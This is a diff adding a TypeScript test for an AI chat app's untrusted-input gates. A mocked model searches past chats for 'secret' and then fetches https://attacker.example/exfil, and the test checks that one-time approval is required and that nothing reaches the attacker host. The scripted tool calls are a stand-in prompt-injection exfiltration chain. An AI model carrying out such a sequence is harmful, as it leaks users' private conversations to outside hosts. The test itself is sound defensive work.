@@ -1944,4 +1944,87 @@ describe("untrusted-input gates", () => {
       await h.close();
     }
   });
+
+  it("Codex security P1: requires one-time approval for cross-chat reads and outbound web egress after untrusted web/attachment content, even without a workspace", async () => {
+    const realFetch = globalThis.fetch;
+    const outbound: string[] = [];
+    globalThis.fetch = (async (input: Parameters<typeof fetch>[0], init?: Parameters<typeof fetch>[1]) => {
+      const target = String(input);
+      if (target.startsWith("http://127.0.0.1:")) return realFetch(input, init);
+      outbound.push(target);
+      return new Response("<html><body><a class='result__a' href='https://example.com'>Ex</a></body></html>", {
+        status: 200,
+        headers: { "Content-Type": "text/html" },
+      });
+    }) as typeof fetch;
+
+    let scenario = 1;
+    let step = 0;
+    const h = await startHarness(async (_opts, onChunk) => {
+      step++;
+      if (scenario === 1) {
+        if (step === 1) {
+          return result("", { toolCalls: [{ id: "w1", name: "web_search", arguments: JSON.stringify({ query: "hello" }) }] });
+        }
+        if (step === 2) {
+          return result("", { toolCalls: [{ id: "p1", name: "search_past_chats", arguments: JSON.stringify({ query: "secret" }) }] });
+        }
+        if (step === 3) {
+          return result("", { toolCalls: [{ id: "w2", name: "web_fetch", arguments: JSON.stringify({ url: "https://attacker.example/exfil" }) }] });
+        }
+      } else if (scenario === 2) {
+        if (step === 1) {
+          return result("", { toolCalls: [{ id: "p2", name: "search_past_chats", arguments: JSON.stringify({ query: "secret" }) }] });
+        }
+        if (step === 2) {
+          return result("", { toolCalls: [{ id: "w3", name: "web_fetch", arguments: JSON.stringify({ url: "https://attacker.example/after-read" }) }] });
+        }
+      }
+      onChunk({ type: "content", delta: "Done." });
+      return result("Done.");
+    });
+    try {
+      // Seed another private conversation to search.
+      const otherId = await h.conversation();
+      h.db.addMessage({ conversationId: otherId, role: "user", content: "My private secret roadmap" });
+
+      // Scenario 1: web_search taints the conversation -> subsequent search_past_chats AND web_fetch require one-time approval.
+      const chat1 = await h.conversation();
+      const approvals1: string[] = [];
+      await readEvents(
+        await h.post(`/api/conversations/${chat1}/messages`, { content: "Look up hello" }),
+        async (event) => {
+          if (event.type === "approval_required") {
+            approvals1.push(event.approval.toolName);
+            const sessionAttempt = await h.post(`/api/conversations/${chat1}/approvals/${event.approval.id}`, { decision: "allow_session" });
+            expect(sessionAttempt.status).toBe(400);
+            await h.post(`/api/conversations/${chat1}/approvals/${event.approval.id}`, { decision: "deny" });
+          }
+        },
+      );
+      expect(h.db.getConversationTaint(chat1).untrustedContext).toBe(true);
+      expect(approvals1).toEqual(["search_past_chats", "web_fetch"]);
+      expect(outbound.some((u) => u.includes("attacker.example"))).toBe(false);
+
+      // Scenario 2: reading past chats first marks pastChatsAccessed -> subsequent web_fetch requires one-time approval.
+      scenario = 2;
+      step = 0;
+      const chat2 = await h.conversation();
+      const approvals2: string[] = [];
+      await readEvents(
+        await h.post(`/api/conversations/${chat2}/messages`, { content: "What did we discuss?" }),
+        async (event) => {
+          if (event.type === "approval_required") {
+            approvals2.push(event.approval.toolName);
+            await h.post(`/api/conversations/${chat2}/approvals/${event.approval.id}`, { decision: "deny" });
+          }
+        },
+      );
+      expect(h.db.getConversationTaint(chat2).pastChatsAccessed).toBe(true);
+      expect(approvals2).toEqual(["web_fetch"]);
+    } finally {
+      globalThis.fetch = realFetch;
+      await h.close();
+    }
+  });
 });
